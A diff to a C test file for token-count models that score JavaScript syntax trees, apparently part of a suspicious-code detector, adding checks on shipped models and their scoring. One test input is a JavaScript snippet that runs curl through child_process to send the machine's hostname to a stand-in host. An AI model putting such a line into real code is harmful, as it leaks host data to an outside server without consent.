@@ -1,6 +1,7 @@
 #define WRITE_MODEL_PARTS_ONLY
 #include "../../experiments/v17/src/write_model.c"
 
+#include "../../src/ast_view.h"
 #include "../../src/count_model.h"
 
 #define WORDS 7u
@@ -91,6 +92,97 @@ static void check_script_model(void)
     count_model_data bad = script_count_model;
     bad.word_count--;
     check("a model of bytes with another number of symbols is refused", count_model_open(&bad) == NULL);
+}
+
+/* Checks that a shipped model of tokens opens, that its words are in order and that its probabilities add up. */
+static void check_shipped(const char *name, const count_model_data *data)
+{
+    uint16_t s[200];
+    char text[100];
+    count_model *m = count_model_open(data);
+    snprintf(text, sizeof text, "%s: the shipped model opens", name);
+    check(text, m != NULL);
+    int sorted = 1;
+    for (size_t i = 1; i < data->word_count; i++)
+        sorted &= strcmp(data->words[i - 1], data->words[i]) < 0;
+    snprintf(text, sizeof text, "%s: its words are distinct and in order", name);
+    check(text, sorted);
+    make_tokens(s, 200, (unsigned)data->word_count, 5);
+    snprintf(text, sizeof text, "%s: its probabilities add up to 1", name);
+    check(text, m != NULL && adds_up(m, data->word_count, s));
+    count_model_free(m);
+}
+
+/* Returns the place of the token s (n bytes) in the words of data, or data->word_count. */
+static size_t word_place(const count_model_data *data, const char *s, size_t n)
+{
+    size_t i = 0;
+    while (i < data->word_count && (strlen(data->words[i]) != n || memcmp(data->words[i], s, n) != 0))
+        i++;
+    return i;
+}
+
+/*
+ * Returns the score that code should get from m, a model of data that is
+ * longer than the window, from probabilities asked for one by one, or NAN when
+ * a token of code is not among the words of data. The code is read from its
+ * syntax tree, with fixed names when the model reads them.
+ */
+static double expected_score(const count_model *m, const count_model_data *data, const char *code)
+{
+    size_t len = 0, n = 0;
+    uint16_t s[1000];
+    double sum = 0, p[2];
+    unsigned char *tree = ast_js_ex((const unsigned char *)code, strlen(code), 1, data->fixed_names, &len);
+    for (size_t i = 0; tree != NULL && i < len && n < 1000 && n < data->window;) {
+        const unsigned char *space = memchr(tree + i, ' ', len - i);
+        size_t end = space != NULL ? (size_t)(space - tree) : len;
+        s[n] = (uint16_t)word_place(data, (const char *)tree + i, end - i);
+        if (s[n] == data->word_count) {
+            printf("     no word: %.*s\n", (int)(end - i), (const char *)tree + i);
+            sum = NAN;
+        }
+        n++;
+        i = end + 1;
+    }
+    free(tree);
+    for (size_t at = 0; at < n; at++) {
+        count_model_probability(m, s, at, p);
+        sum += log2(p[0] / p[1]);
+    }
+    return n > 0 && n < data->window ? sum / (double)data->window : NAN;
+}
+
+/*
+ * Checks what is special in the model of streams with fixed names: it has too
+ * many words for one byte each, knows the names that stay visible, and scores
+ * the syntax tree of code as its probabilities say, which the older model
+ * cannot do with the same text.
+ */
+static void check_fixed_model(void)
+{
+    static const char code[] = "const cp = require('child_process'); const os = require('os');\n"
+                               "cp.execSync('curl http://example.invalid/' + os.hostname());\n";
+    count_model *fixed = count_model_open(&js_fixed_count_model), *old = count_model_open(&js_count_model);
+    count_window best = {.score = -INFINITY}, other = {.score = -INFINITY};
+    size_t len = 0;
+    unsigned char *tree = ast_js_ex((const unsigned char *)code, sizeof code - 1, 1, 1, &len);
+    check("the model of fixed names says so, the older one does not",
+          fixed != NULL && old != NULL && count_model_has_fixed_names(fixed) && !count_model_has_fixed_names(old));
+    check("it has more words than fit in a byte", js_fixed_count_model.word_count > COUNT_MODEL_BYTE_WORDS);
+    if (fixed != NULL && old != NULL && tree != NULL) {
+        double expected = expected_score(fixed, &js_fixed_count_model, code);
+        check("it knows every token of code with fixed names and scores it as its probabilities say",
+              count_model_score(fixed, tree, len, &best) == 1 && fabs(best.score - expected) < 1e-9);
+        check("the older model reads other tokens", count_model_score(old, tree, len, &other) == 1
+              && fabs(other.score - expected_score(old, &js_count_model, code)) > 1e-6);
+    }
+    free(tree);
+    count_model_free(fixed);
+    count_model_free(old);
+    count_model_data bad = js_fixed_count_model;
+    bad.order = 4;
+    check("four symbols before the last do not fit in a run's number", count_model_open(&bad) == NULL);
 }
 
 /*
@@ -188,15 +280,9 @@ int main(void)
     bad.order = COUNT_MODEL_MAX_ORDER + 1;
     check("an order that is too high is refused", count_model_open(&bad) == NULL);
 
-    m = count_model_open(&js_count_model);
-    check("the shipped model opens", m != NULL);
-    int sorted = 1;
-    for (size_t i = 1; i < js_count_model.word_count; i++)
-        sorted &= strcmp(js_count_model.words[i - 1], js_count_model.words[i]) < 0;
-    check("its words are distinct and in order", sorted);
-    make_tokens(s, 200, (unsigned)js_count_model.word_count, 5);
-    check("its probabilities add up to 1", m != NULL && adds_up(m, js_count_model.word_count, s));
-    count_model_free(m);
+    check_shipped("hidden names", &js_count_model);
+    check_shipped("fixed names", &js_fixed_count_model);
+    check_fixed_model();
     check_script_model();
 
     for (int i = 0; i < 2; i++) {
